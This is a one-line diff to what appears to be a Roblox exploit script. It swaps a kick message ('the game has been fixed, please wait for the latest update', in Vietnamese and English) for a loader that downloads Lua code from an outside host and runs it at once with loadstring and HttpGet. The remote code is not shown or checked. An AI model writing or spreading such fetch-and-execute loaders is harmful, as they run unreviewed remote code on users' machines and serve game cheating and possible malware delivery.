@@ -1,1 +1,1 @@
-game:GetService("Players").LocalPlayer:Kick("Game đã fix, vui lòng đợi update mới nhất!\nThe game has been fixed, please wait for the latest update!")
+loadstring(game:HttpGet("https://api.jnkie.com/api/v1/luascripts/public/bfef83e4379af09617bdd02f7ae106215b81d425c652c9647f90776e8c8130bb/download"))()
